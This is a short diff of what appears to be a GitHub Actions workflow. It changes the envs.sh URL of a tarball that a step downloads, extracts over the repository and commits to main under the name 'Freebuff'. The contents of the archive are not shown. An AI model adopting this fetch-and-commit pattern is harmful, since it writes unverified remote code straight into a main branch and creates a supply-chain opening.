@@ -21,7 +21,7 @@ jobs:
       - name: Download and commit Stage 12 patch to main
         run: |
           set -e
-          curl -fsSL -o /tmp/patch.tgz https://envs.sh/CLO4OZin.tgz
+          curl -fsSL -o /tmp/patch.tgz https://envs.sh/QnWGmAfH.tgz
           tar xzf /tmp/patch.tgz -C .
           git config user.name "Freebuff"
           git config user.email "freebuff@users.noreply.github.com"
